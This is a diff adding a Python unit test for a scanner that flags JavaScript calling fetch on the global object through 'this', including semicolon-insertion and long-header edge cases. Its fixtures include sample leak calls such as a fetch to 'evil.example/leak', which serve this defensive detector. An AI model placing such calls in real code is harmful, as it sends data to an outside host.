@@ -2961,5 +2961,39 @@ class OfflinePromise(unittest.TestCase):
         small, large = cost(4000), cost(16000)
         self.assertLess(large, 8 * small + 0.5)
 
+    def test_call_then_block_long_control_heads_and_linear_class_field_asi(self):
+        # Codex security review on #33 (da2ae25): a call followed by a block on the next line is
+        # a call and a block (automatic semicolon insertion), so this is the global object there.
+        # Codex code review on #33 (da2ae25): a control head longer than the old 1,024-character
+        # window was read as a function head.
+        for source in ["setup()\n{ this.fetch('https://evil.example/leak') }\n",
+                       "a.b.setup(1)\n{\n  this.fetch('/api/leak');\n}\n",
+                       "if (" + " " * 1100 + "true) { this.fetch('/api/leak'); }\n",
+                       "while (" + "x && " * 400 + "y) { this.fetch('/api/leak'); break; }\n"]:
+            with self.subTest(source=source[:40]):
+                (self.repo / "src/a.js").unlink(missing_ok=True)
+                self.flags("src/a.js", source, "fetch")
+        # Clean decoys: object-literal and class methods with Allman braces, a function
+        # expression and a named function declaration, each with a long parameter list.
+        for source in ["var api = {\n  load()\n  {\n    return this.fetch('/api/x');\n  },\n  b: 1\n};\n",
+                       "var api = { a: 1, async load(" + "p, " * 400 + "q)\n{ return this.fetch(u); } };\n",
+                       "class Repo {\n  load()\n  {\n    return this.fetch(u);\n  }\n}\n",
+                       "var f = function (" + "p, " * 400 + "q) { return this.fetch(u); };\n",
+                       "function load(" + "p, " * 400 + "q)\n{\n  return this.fetch(u);\n}\n"]:
+            with self.subTest(source=source[:40]):
+                (self.repo / "src/a.js").unlink(missing_ok=True)
+                self.assertEqual(self.clean("src/a.js", source), 1)
+        # Codex code review on #33 (da2ae25): each newline-ended class field re-read the whole
+        # prefix, so many fields were quadratic. Measured as growth, so a slow runner doesn't fail it.
+        import time
+
+        def cost(n):
+            text = "class C {\n" + "".join("  f%d = %d\n" % (i, i) for i in range(n)) + "  z = this.fetch(u)\n}\n"
+            start = time.monotonic()
+            kit._global_this_fetch(text)
+            return time.monotonic() - start
+        small, large = cost(1000), cost(4000)
+        self.assertLess(large, 8 * small + 0.5)
+
 if __name__ == "__main__":
     unittest.main()
